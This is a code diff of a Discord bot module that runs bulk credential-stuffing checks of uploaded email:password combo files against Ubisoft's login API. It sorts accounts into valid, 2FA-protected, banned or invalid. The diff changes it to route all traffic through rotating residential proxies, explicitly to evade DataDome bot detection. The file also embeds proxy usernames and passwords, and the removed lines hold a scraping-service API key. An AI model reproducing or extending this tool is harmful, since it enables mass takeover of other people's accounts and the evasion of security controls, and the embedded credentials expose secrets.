@@ -1,5 +1,7 @@
 """
-checker_cog.py — Discord /check and /debugcheck commands
+checker_cog.py — Discord /check and /debugcheck
+Routes directly through residential proxies — no ScraperAPI, no CAPTCHA solver needed.
+Residential IPs bypass DataDome natively.
 """
 
 import asyncio
@@ -21,13 +23,12 @@ UBI_ORIGIN_APP_ID = "412802ed-8163-4642-a931-8299f209fecb"
 UBI_SESSION_ID    = "c436e7c9-8cda-4716-abbf-91f013716fb6"
 UBI_SESSIONS      = "https://public-ubiservices.ubi.com/v3/profiles/sessions"
 UA                = "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1"
-SCRAPER_API_KEY   = "b7fd7d75aee2ce6a5c65020d1b80a4a2"
 
 MAX_COMBOS_PER_CHECK = 10_000
 DEFAULT_THREADS      = 100
 
+# Residential proxies ONLY — datacenter IPs trigger DataDome
 _RAW_PROXIES = [
-    # IPRoyal residential
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-6XfQDXHm_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-C5Sulmk1_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Uj4u9J50_lifetime-30m",
@@ -53,18 +54,6 @@ _RAW_PROXIES = [
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-9pnYWhX0_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-OqKMMzMh_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-H6qn0FYj_lifetime-30m",
-    
-    # New datacenter proxies
-    "45.38.107.97:6014:nkqzjcbl:qxlj1mwjf8m2",
-    "64.137.96.74:6641:nkqzjcbl:qxlj1mwjf8m2",
-    "198.23.243.226:6361:nkqzjcbl:qxlj1mwjf8m2",
-    "38.154.185.97:6370:nkqzjcbl:qxlj1mwjf8m2",
-    "191.96.254.138:6185:nkqzjcbl:qxlj1mwjf8m2",
-    "198.46.161.42:5092:nkqzjcbl:qxlj1mwjf8m2",
-    "64.137.10.153:5803:nkqzjcbl:qxlj1mwjf8m2",
-    "104.164.49.38:7693:nkqzjcbl:qxlj1mwjf8m2",
-    "23.26.71.145:5628:nkqzjcbl:qxlj1mwjf8m2",
-    "104.239.107.47:5699:nkqzjcbl:qxlj1mwjf8m2",
 ]
 
 PROXIES = []
@@ -77,8 +66,8 @@ for _p in _RAW_PROXIES:
 def _rproxy() -> str:
     return random.choice(PROXIES)
 
-def _headers(auth: str, dd_cookie: str = "") -> dict:
-    h = {
+def _headers(auth: str) -> dict:
+    return {
         "Content-Type"              : "application/json",
         "Ubi-AppId"                 : UBI_APP_ID,
         "Ubi-Origin-AppId"          : UBI_ORIGIN_APP_ID,
@@ -91,61 +80,54 @@ def _headers(auth: str, dd_cookie: str = "") -> dict:
         "Sec-Fetch-Site"            : "cross-site",
         "Sec-Fetch-Mode"            : "cors",
     }
-    if dd_cookie:
-        h["Cookie"] = f"datadome={dd_cookie}"
-    return h
 
-async def _scraper_post(session: aiohttp.ClientSession, auth: str, dd_cookie: str = "") -> tuple:
-    import urllib.parse
-    target = urllib.parse.quote(UBI_SESSIONS, safe="")
-    scraper_url = f"http://api.scraperapi.com?api_key={SCRAPER_API_KEY}&url={target}&keep_headers=true&device_type=mobile"
-
-    h = _headers(auth, dd_cookie)
+async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
+    token = base64.b64encode(f"{email}:{password}".encode()).decode()
+    proxy = _rproxy()
     try:
         async with session.post(
-            scraper_url,
-            headers=h,
+            UBI_SESSIONS,
+            headers=_headers(f"Basic {token}"),
             json={},
             ssl=False,
-            timeout=aiohttp.ClientTimeout(total=60),
+            proxy=proxy,
+            timeout=aiohttp.ClientTimeout(total=20),
         ) as r:
             status = r.status
             try:
                 data = await r.json(content_type=None)
             except Exception:
                 data = {}
-        return status, data
+
+        twofa  = data.get("twoFactorAuthenticationTicket")
+        ticket = data.get("ticket")
+        pid    = data.get("profileId") or data.get("userId")
+        msg    = data.get("message", "").lower()
+        code   = data.get("errorCode", 0)
+
+        if ticket:
+            return "VALID_NFA", f"{email}:{password} | UID:{pid}"
+        if twofa:
+            return "VALID_2FA", f"{email}:{password}"
+        if status == 401:
+            if "banned" in msg or code in (2008, 2009):
+                return "BANNED", f"{email}:{password}"
+            return "INVALID", f"{email}:{password}"
+        if status == 403:
+            if "captcha-delivery.com" in str(data):
+                return "INACCESSIBLE", f"{email}:{password} | datadome_triggered"
+            if "banned" in msg:
+                return "BANNED", f"{email}:{password}"
+            return "INACCESSIBLE", f"{email}:{password} | {msg[:60]}"
+        if status == 429:
+            return "INACCESSIBLE", f"{email}:{password} | rate_limited"
+        return "INACCESSIBLE", f"{email}:{password} | http_{status}"
+
+    except asyncio.TimeoutError:
+        return "INACCESSIBLE", f"{email}:{password} | timeout"
     except Exception as e:
-        return 0, {"error": str(e)}
+        return "ERRORS", f"{email}:{password} | {str(e)[:60]}"
 
-async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
-    token = base64.b64encode(f"{email}:{password}".encode()).decode()
-    
-    status, data = await _scraper_post(session, f"Basic {token}")
-    if status == 0:
-        return "ERRORS", f"{email}:{password} | {data.get('error','network_error')}"
-
-    twofa  = data.get("twoFactorAuthenticationTicket")
-    ticket = data.get("ticket")
-    pid    = data.get("profileId") or data.get("userId")
-    msg    = data.get("message", "").lower()
-    code   = data.get("errorCode", 0)
-
-    if ticket:
-        return "VALID_NFA", f"{email}:{password} | UID:{pid}"
-    if twofa:
-        return "VALID_2FA", f"{email}:{password}"
-    if status == 401:
-        if "banned" in msg or code in (2008, 2009):
-            return "BANNED", f"{email}:{password}"
-        return "INVALID", f"{email}:{password}"
-    if status == 403:
-        if "banned" in msg:
-            return "BANNED", f"{email}:{password}"
-        return "INACCESSIBLE", f"{email}:{password}"
-    if status == 429:
-        return "INACCESSIBLE", f"{email}:{password}"
-    return "INACCESSIBLE", f"{email}:{password}"
 
 async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
     results   = defaultdict(list)
@@ -163,6 +145,7 @@ async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
         await asyncio.gather(*[bounded(session, e, p) for e, p in combos])
 
     return dict(results)
+
 
 class Checker(commands.Cog):
     def __init__(self, bot):
@@ -196,32 +179,10 @@ class Checker(commands.Cog):
                     status = r.status
                     body   = await r.text()
 
-                data = {}
-                try:
-                    import json
-                    data = json.loads(body)
-                except Exception:
-                    pass
-
-                captcha_url = data.get("url", "")
-                if status == 403 and "captcha-delivery.com" in captcha_url:
-                    await interaction.followup.send(
-                        f"⏳ DataDome CAPTCHA detected. Retrying via ScraperAPI...",
-                        ephemeral=True)
-                    
-                    # Using scraper API for the retry
-                    status, data = await _scraper_post(session, f"Basic {token}")
-                    if status == 0:
-                        await interaction.followup.send(f"❌ ScraperAPI error: {data.get('error')}", ephemeral=True)
-                    else:
-                        await interaction.followup.send(
-                            f"**HTTP {status}** (via ScraperAPI)\n```json\n{str(data)[:1800]}\n```",
-                            ephemeral=True)
-                else:
-                    await interaction.followup.send(
-                        f"**HTTP {status}** (proxy: `{proxy.split('@')[-1]}`)\n```json\n{body[:1800]}\n```",
-                        ephemeral=True)
-
+            await interaction.followup.send(
+                f"**HTTP {status}** (proxy: `{proxy.split('@')[-1]}`)\n```json\n{body[:1800]}\n```",
+                ephemeral=True
+            )
         except Exception as e:
             await interaction.followup.send(f"❌ Exception: `{e}`", ephemeral=True)
 
@@ -230,13 +191,13 @@ class Checker(commands.Cog):
         file="Upload a .txt file with email:pass combos",
         threads="Concurrent threads (default 100, max 500)"
     )
-    async def check(self, interaction: discord.Interaction, file: discord.Attachment, threads: int = DEFAULT_THREADS):
+    async def check(self, interaction: discord.Interaction,
+                    file: discord.Attachment,
+                    threads: int = DEFAULT_THREADS):
         if not await utils.owner_only(interaction):
             return
-
         if interaction.user.id in self.running:
             return await interaction.response.send_message("❌ Already running a check.", ephemeral=True)
-
         if not file.filename.endswith(".txt"):
             return await interaction.response.send_message("❌ Please upload a .txt file.", ephemeral=True)
 
@@ -260,21 +221,15 @@ class Checker(commands.Cog):
 
         if not combos:
             return await interaction.followup.send("❌ No valid combos found.", ephemeral=True)
-
         if len(combos) > MAX_COMBOS_PER_CHECK:
             return await interaction.followup.send(
-                f"❌ Max {MAX_COMBOS_PER_CHECK:,} combos per check. File has {len(combos):,}.",
-                ephemeral=True)
+                f"❌ Max {MAX_COMBOS_PER_CHECK:,} combos. File has {len(combos):,}.", ephemeral=True)
 
         self.running[interaction.user.id] = True
-
         progress_msg = await interaction.followup.send(
             embed=discord.Embed(
                 title="🔄 Checking...",
-                description=(
-                    f"**{len(combos):,}** combos · **{threads}** threads\n"
-                    "Please wait..."
-                ),
+                description=f"**{len(combos):,}** combos · **{threads}** threads · **{len(PROXIES)}** residential proxies",
                 color=0x5865F2),
             ephemeral=True, wait=True)
 
@@ -324,12 +279,11 @@ class Checker(commands.Cog):
                 files.append(discord.File(io.BytesIO(content), filename=fname))
 
         await progress_msg.edit(embed=embed)
-
         if files:
             await interaction.followup.send(
                 content=f"📁 **Results** — {len(files)} file(s):",
-                files=files,
-                ephemeral=True)
+                files=files, ephemeral=True)
+
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
